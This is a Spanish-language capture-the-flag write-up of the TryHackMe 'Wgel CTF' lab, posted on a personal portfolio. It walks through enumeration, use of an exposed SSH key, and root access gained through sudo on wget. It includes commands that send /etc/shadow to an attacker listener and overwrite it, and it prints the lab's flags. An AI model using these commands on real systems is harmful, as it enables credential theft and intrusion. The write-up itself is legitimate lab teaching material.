@@ -1,0 +1,383 @@
+<!DOCTYPE html>
+
+<!--
+  portfolYOU Jekyll theme by yousinix
+  Free for personal and commercial use under the MIT license
+  https://github.com/yousinix/portfolYOU
+-->
+
+<html lang="en" class="h-100">
+
+<head>
+
+  
+  
+  
+
+  
+
+  <meta charset="utf-8">
+  <meta http-equiv="X-UA-Compatible" content="IE=edge">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+
+  <meta property="og:type" content="website">
+  <meta property="og:title" content="Wgel CTF - TryHackMe">
+  <meta property="og:description" content="Cybersecurity Researcher, Pentester and Developer.">
+  <meta property="og:image" content="/assets/images/profile.png">
+
+  <title>Wgel CTF - TryHackMe</title>
+  <meta name="description" content="Cybersecurity Researcher, Pentester and Developer.">
+
+  <link rel="shortcut icon" type="image/x-icon" href="/assets/favicon.ico">
+
+  <!-- Theme style -->
+  <script src="/assets/js/theme.js"></script>
+
+  <!-- Font Awesome CDN -->
+  <link rel="stylesheet" href="https://use.fontawesome.com/releases/v5.15.4/css/all.css">
+
+  <!-- Bootstrap CSS CDN -->
+  <link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/bootstrap@4.6.0/dist/css/bootstrap.min.css">
+
+  <!-- Animate CSS CDN -->
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/animate.css/3.7.0/animate.css">
+
+  <!-- Custom CSS -->
+  <link rel="stylesheet" href="/assets/css/style.css">
+
+</head>
+
+
+<body class="h-100 d-flex flex-column">
+
+  <main class="flex-shrink-0 container mt-5">
+    <nav class="navbar navbar-expand-lg navbar-themed">
+
+  <a class="navbar-brand" href="/"><h5><b>Dryke</b></h5></a>
+
+  <button class="navbar-toggler" type="button" data-toggle="collapse" data-target="#navbarNavAltMarkup" aria-controls="navbarNavAltMarkup" aria-expanded="false" aria-label="Toggle navigation">
+    <i class="fas fa-1x fa-bars text-themed"></i>
+  </button>
+
+  <div class="collapse navbar-collapse" id="navbarNavAltMarkup">
+    <div class="navbar-nav ml-auto"><a class="nav-item nav-link active" href="/writeups/">Writeups</a>
+
+      <a class="nav-item nav-link " href="/about/">About Me</a>
+
+      
+
+      <a class="nav-item nav-link" href="https://github.com/dryke48" target="_blank">
+        <i class="fab fa-github"></i>
+      </a>
+
+      <span id="theme-toggler" class="nav-item nav-link" role="button" onclick="toggleTheme()"></span>
+    </div>
+  </div>
+
+</nav>
+
+    <div class="col-lg-10 mx-auto mt-5 markdown-body">
+  <div class="writeup-header mb-4">
+
+  <h1>Wgel CTF - TryHackMe</h1>
+
+  
+    <p class="text-muted">
+      <i class="far fa-calendar"></i>
+      18/04/2026
+    </p>
+  
+
+  
+    <div class="mb-2">
+      
+        <span class="badge bg-primary">
+          TryHackMe
+        </span>
+      
+    </div>
+  
+
+  
+    <div class="mb-3">
+      
+        <span class="badge bg-secondary">
+          Linux
+        </span>
+      
+        <span class="badge bg-secondary">
+          Information Disclosure
+        </span>
+      
+        <span class="badge bg-secondary">
+          SSH
+        </span>
+      
+        <span class="badge bg-secondary">
+          File Exposure
+        </span>
+      
+        <span class="badge bg-secondary">
+          Sudo
+        </span>
+      
+        <span class="badge bg-secondary">
+          Wget
+        </span>
+      
+    </div>
+  
+
+</div>
+
+<div class="writeup-content">
+  <p><img src="/assets/images/thm-writeup-wgelctf/wgelctf_logo.png" alt="Logo Máquina Wgel CTF" /></p>
+
+<p>Para resolver Wgel CTF se realizó un reconocimiento inicial identificando servicios SSH y HTTP. Durante la enumeración se descubrió un archivo sensible expuesto en el servidor web que contenía una clave privada SSH, permitiendo el acceso al sistema. Finalmente, se escalaron privilegios aprovechando permisos <code class="language-plaintext highlighter-rouge">sudo</code> sobre el binario <code class="language-plaintext highlighter-rouge">wget</code>, lo que permitió modificar el archivo <code class="language-plaintext highlighter-rouge">/etc/shadow</code> y obtener acceso como <code class="language-plaintext highlighter-rouge">root</code>.</p>
+
+<h2 id="reconocimiento">Reconocimiento</h2>
+
+<p>Primero, realizamos un escaneo con Nmap para descubrir los puertos y servicios que están expuestos en la máquina.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>nmap <span class="nt">-p-</span> <span class="nt">--open</span> <span class="nt">-sVC</span> <span class="nt">--min-rate</span> 5000 <span class="nt">-n</span> <span class="nt">-Pn</span> &lt;IP victima&gt;
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-wgelctf/scanPorts.png" alt="Escaneo puertos Nmap" /></p>
+
+<p>Como podemos ver, nos ha reportado varios puertos abiertos: el puerto 22 <strong><em>SSH</em></strong> y el puerto 80 servidor <strong><em>Apache</em></strong>.</p>
+
+<h2 id="enumeración">Enumeración</h2>
+
+<p>Una vez hemos comprobado qué puertos están abiertos y que se está ejecutando en ellos, vamos a indagar más.</p>
+
+<p>Primero, el puerto 22 SSH es un protocolo que nos permite entablar una conexión remota con la máquina víctima proporcionándonos una shell, pero no podemos acceder ya que necesitamos credenciales válidas.</p>
+
+<p>Después, está el puerto 80 servidor Apache al que accederemos mediante el navegador. Nos muestra una página por defecto de Apache2.</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>http://&lt;IP victima&gt;/
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-wgelctf/accesoServerApache.png" alt="Acceso servidor Apache" /></p>
+
+<p>Si vemos su código fuente, podemos ver un comentario hacia una persona llamada <code class="language-plaintext highlighter-rouge">jessie</code>, puede ser un usuario de la máquina víctima.</p>
+
+<p><img src="/assets/images/thm-writeup-wgelctf/códigoFuentePaginaPrincipal.png" alt="Código Fuente Página Principal" /></p>
+
+<p>Para analizar más en detalle, vamos a hacer descubrimientos de directorios en el servidor. Para ello, utilizaremos la herramienta Gobuster que nos reportará que directorios válidos podemos acceder.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>gobuster <span class="nb">dir</span> <span class="nt">-w</span> /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt <span class="nt">-u</span> http://&lt;IP victima&gt;/ <span class="nt">-t</span> 100 <span class="nt">-r</span>
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-wgelctf/gobusterServerApache.png" alt="Enumerar Gobuster servidor Apache" /></p>
+
+<p>Nos ha reportado un directorio accesible: <code class="language-plaintext highlighter-rouge">/sitemap</code>. Al acceder al directorio <code class="language-plaintext highlighter-rouge">/sitemap</code>, podemos ver que se trata de una página web en desarrollo que utiliza <strong><em>Unapp Template</em></strong>.</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>http://&lt;IP victima&gt;/sitemap/
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-wgelctf/directorioSitemapApache.png" alt="Directorio Sitemap Apache" /></p>
+
+<p>Parece que no tenemos mucha información, vamos a hacer descubrimientos de directorios/archivos en dicho sitio web (<code class="language-plaintext highlighter-rouge">/sitemap</code>), para ver si podemos encontrar algo más que nos ayude a comprometer la máquina. Para ello, utilizaremos nuevamente la herramienta Gobuster.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>gobuster <span class="nb">dir</span> <span class="nt">-w</span> /usr/share/wordlists/dirb/common.txt <span class="nt">-u</span> http://&lt;IP victima&gt;/sitemap <span class="nt">-t</span> 100
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-wgelctf/gobusterSitemapServerApache.png" alt="Enumerar Gobuster Directorio Sitemap servidor Apache" /></p>
+
+<p>Nos ha reportado varios directorios accesibles, pero el más destacable es: <code class="language-plaintext highlighter-rouge">/.ssh</code>. Al acceder al directorio <code class="language-plaintext highlighter-rouge">/.ssh</code>, podemos ver un archivo llamado <code class="language-plaintext highlighter-rouge">id_rsa</code>.</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>http://&lt;IP victima&gt;/sitemap/.ssh
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-wgelctf/directorioSSHApache.png" alt="Directorio SSH Apache" /></p>
+
+<p>Se trata de una clave privada que permite autenticación por clave en el servicio SSH.</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>http://&lt;IP victima&gt;/sitemap/.ssh/id_rsa
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-wgelctf/archivoRsaApache.png" alt="Archivo Rsa Apache" /></p>
+
+<h2 id="explotación">Explotación</h2>
+
+<p>Teniendo todos los datos que hemos enumerado en la fase anterior, vamos a intentar acceder al sistema mediante el servicio SSH.</p>
+
+<p>Primero, vamos a almacenar la clave privada en nuestro directorio para más tarde utilizarla.</p>
+
+<p><img src="/assets/images/thm-writeup-wgelctf/almacenarClavePrivada.png" alt="Almacenar Clave Privada" /></p>
+
+<p>Antes de todo, vamos a darles permisos a dicha clave privada, ya que si no tiene los permisos correctos no podremos acceder.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">chmod </span>600 id_rsa
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-wgelctf/permisosRSA.png" alt="Permisos RSA" /></p>
+
+<p>Luego, ya podemos acceder con dicho usuario (<code class="language-plaintext highlighter-rouge">jessie</code>) y la clave privada (<code class="language-plaintext highlighter-rouge">id_rsa</code>) que hemos obtenido por el servicio SSH.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>ssh <span class="nt">-i</span> id_rsa jessie@&lt;IP victima&gt;
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-wgelctf/accesoSSH.png" alt="Acceso SSH" /></p>
+
+<p>Por último, podemos obtener la flag del usuario (<code class="language-plaintext highlighter-rouge">057c67131c3d5e42dd5cd3075b198ff6</code>) que se encuentra en su directorio personal en la carpeta <code class="language-plaintext highlighter-rouge">Documents/</code>.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">cat </span>Documents/user_flag.txt
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-wgelctf/flagUser.png" alt="Flag User" /></p>
+
+<h2 id="post-explotación">Post-explotación</h2>
+
+<p>Ahora que tenemos acceso a la máquina víctima, solo debemos de elevar privilegios hacia el usuario <code class="language-plaintext highlighter-rouge">root</code>.</p>
+
+<p>Analizando un poco más la máquina, podemos ver que tenemos dos permisos de <code class="language-plaintext highlighter-rouge">sudo</code>: permisos completos pero no tenemos la contraseña de nuestro usuario y permisos para ejecutar <code class="language-plaintext highlighter-rouge">/usr/bin/wget</code>, todo esto se ejecuta con el usuario <code class="language-plaintext highlighter-rouge">root</code>.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">sudo</span> <span class="nt">-l</span>
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-wgelctf/sudoPermisos.png" alt="Sudo Permisos" /></p>
+
+<p>Para escalar privilegios hasta <code class="language-plaintext highlighter-rouge">root</code>, vamos a aprovechar que dicho usuario puede ejecutar el binario <code class="language-plaintext highlighter-rouge">/usr/bin/wget</code>. En la página <strong><em>GTFOBins</em></strong>, podemos encontrar diferentes payloads para ejecutar con permisos <code class="language-plaintext highlighter-rouge">sudo</code>.</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>https://gtfobins.org/
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-wgelctf/gtfobinsPayloadUpload.png" alt="GTFOBins Payload Upload" /></p>
+
+<p><img src="/assets/images/thm-writeup-wgelctf/gtfobinsPayloadDownload.png" alt="GTFOBins Payload Download" /></p>
+
+<p>Como podemos ver, este permiso <code class="language-plaintext highlighter-rouge">sudo</code> sobre el binario <code class="language-plaintext highlighter-rouge">/usr/bin/wget</code> nos permite tanto enviar el contenido de cualquier archivo como el sobreescribir dicho archivo de la máquina víctima. Esto es posible ya que <code class="language-plaintext highlighter-rouge">wget</code> puede realizar peticiones HTTP tanto enviando datos (<strong><em>POST</em></strong>) como descargando contenido, lo que permite exfiltrar y sobrescribir archivos en el sistema.</p>
+
+<p>Para ello, primero vamos a obtener el contenido del archivo <code class="language-plaintext highlighter-rouge">/etc/shadow</code> para modificarlo y cambiar el hash de la contraseña del usuario <code class="language-plaintext highlighter-rouge">jessie</code>.</p>
+
+<p>Con la herramienta <code class="language-plaintext highlighter-rouge">netcat</code>, solo debemos de ponernos en escucha por el puerto 4444 en nuestra máquina atacante.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>nc <span class="nt">-lvnp</span> 4444
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-wgelctf/netcatEscuchandoArchivoShadow.png" alt="Netcat Escuchando Archivo Shadow" /></p>
+
+<p>Una vez tenemos la herramienta netcat escuchando por el puerto 4444, ejecutamos dicho payload de Upload para que envíe dicho contenido del archivo <code class="language-plaintext highlighter-rouge">/etc/shadow</code> hacia nuestra máquina atacante.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">sudo</span> /usr/bin/wget <span class="nt">--post-file</span><span class="o">=</span>/etc/shadow &lt;IP atacante&gt;:4444
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-wgelctf/ejecutarPayloadUploadWget.png" alt="Ejecutar Payload Upload Wget" /></p>
+
+<p>Como podemos ver, nos ha proporcionado el contenido del archivo especificado correctamente, y dicho contenido lo guardamos correctamente en el archivo <code class="language-plaintext highlighter-rouge">shadow</code> (copiar y pegar).</p>
+
+<p><img src="/assets/images/thm-writeup-wgelctf/netcatContenidoShadow.png" alt="Netcat Contenido Shadow" /></p>
+
+<p><img src="/assets/images/thm-writeup-wgelctf/contenidoShadow.png" alt="Contenido Shadow" /></p>
+
+<p>Creamos la nueva contraseña hasheada mediante la herramienta <code class="language-plaintext highlighter-rouge">openssl</code>. La nueva contraseña será una sencilla para no complicarnos mucho (<code class="language-plaintext highlighter-rouge">password</code>).</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>openssl passwd <span class="nt">-6</span> <span class="nt">-salt</span> <span class="s1">'salt'</span> <span class="s1">'password'</span>
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-wgelctf/hashNuevaPassword.png" alt="Hash Nueva Password" /></p>
+
+<p>Modificamos el archivo <code class="language-plaintext highlighter-rouge">shadow</code> para que contenga la nueva contraseña hasheada en el usuario <code class="language-plaintext highlighter-rouge">jessie</code>.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>nano shadow
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-wgelctf/archivoShadowNuevoHash.png" alt="Archivo Shadow Nuevo Hash" /></p>
+
+<p>Por último, solo nos falta compartir dicho archivo hacia la máquina víctima mediante un servidor HTTP montado en python3.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>python3 <span class="nt">-m</span> http.server 80
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-wgelctf/python3HTTP.png" alt="Python3 HTTP" /></p>
+
+<p>En la máquina víctima, nos descargamos dicho archivo con el payload Upload del binario <code class="language-plaintext highlighter-rouge">/usr/bin/wget</code> y lo redirigimos hacia el archivo <code class="language-plaintext highlighter-rouge">/etc/shadow</code> para que se apliquen los cambios de contraseña.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">sudo</span> /usr/bin/wget http://&lt;IP atacante&gt;/shadow <span class="nt">-O</span> /etc/shadow
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-wgelctf/ejecutarPayloadDownloadWget.png" alt="Ejecutar Payload Download Wget" /></p>
+
+<p><img src="/assets/images/thm-writeup-wgelctf/python3PeticionHTTP.png" alt="Python3 Petición HTTP" /></p>
+
+<p>Luego, vamos a obtener una shell con permisos <code class="language-plaintext highlighter-rouge">root</code> mediante <code class="language-plaintext highlighter-rouge">sudo</code> y proporcionando la nueva contraseña que hemos modificado anteriormente (<code class="language-plaintext highlighter-rouge">password</code>).</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">sudo</span> /bin/bash
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-wgelctf/shellRoot.png" alt="Shell Root" /></p>
+
+<p>Por último, podemos obtener la flag de root (<code class="language-plaintext highlighter-rouge">b1b968b37519ad1daa6408188649263d</code>) del archivo <code class="language-plaintext highlighter-rouge">root_flag.txt</code> en su directorio personal.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">cat</span> /root/root_flag.txt
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-wgelctf/flagRoot.png" alt="Flag Root" /></p>
+
+<h2 id="conclusión">Conclusión</h2>
+
+<p>En esta máquina se observa una exposición de información sensible a través del servidor web, permitiendo obtener una clave privada SSH y acceder al sistema sin necesidad de credenciales tradicionales.</p>
+
+<p>Una vez dentro, la escalada de privilegios se logra mediante el abuso de permisos sudo sobre el binario <code class="language-plaintext highlighter-rouge">wget</code>, lo que permite tanto la exfiltración como la sobrescritura de archivos críticos como <code class="language-plaintext highlighter-rouge">/etc/shadow</code>. Esto posibilita modificar credenciales del sistema y obtener acceso como <code class="language-plaintext highlighter-rouge">root</code>.</p>
+
+</div>
+
+</div>
+  </main>
+  <footer class="mt-auto py-3 text-center">
+
+  <small class="text-muted mb-2">
+    <i class="fas fa-code"></i> with <i class="fas fa-heart"></i>
+    by <strong>Dryke</strong>
+  </small>
+
+  <div class="container-fluid justify-content-center"><a class="social mx-1"  href="mailto:sergiogonzaleznoria48@gmail.com"
+       style="color: #6c757d"
+       onMouseOver="this.style.color='#db4437'"
+       onMouseOut="this.style.color='#6c757d'">
+      <i class="fas fa-envelope fa-1x"></i>
+    </a><a class="social mx-1"  href="https://www.github.com/dryke48"
+       style="color: #6c757d"
+       onMouseOver="this.style.color='#333333'"
+       onMouseOut="this.style.color='#6c757d'">
+      <i class="fab fa-github fa-1x"></i>
+    </a><a class="social mx-1"  href="https://www.linkedin.com/in/sergio-gonzalez-noria"
+       style="color: #6c757d"
+       onMouseOver="this.style.color='#007bb5'"
+       onMouseOut="this.style.color='#6c757d'">
+      <i class="fab fa-linkedin-in fa-1x"></i>
+    </a>
+
+</div><small id="attribution">
+    theme <a href="https://github.com/yousinix/portfolYOU">portfolYOU</a>
+  </small>
+
+</footer>
+
+  
+  <!-- GitHub Buttons -->
+<script async defer src="https://buttons.github.io/buttons.js"></script>
+
+<!-- jQuery CDN -->
+<script src="https://ajax.googleapis.com/ajax/libs/jquery/3.3.1/jquery.min.js"></script>
+
+<!-- Popper.js CDN -->
+<script src="https://cdnjs.cloudflare.com/ajax/libs/popper.js/1.14.6/umd/popper.min.js"></script>
+
+<!-- Bootstrap JS CDN -->
+<script src="https://stackpath.bootstrapcdn.com/bootstrap/4.3.1/js/bootstrap.min.js"></script>
+
+<!-- wow.js CDN & Activation -->
+<script src="https://cdnjs.cloudflare.com/ajax/libs/wow/1.1.2/wow.js"></script>
+<script> new WOW().init(); </script>
+
+<!-- Initialize all tooltips -->
+<script>
+$(function () {
+    $('[data-toggle="tooltip"]').tooltip()
+})
+</script>
+</body>
+
+</html>
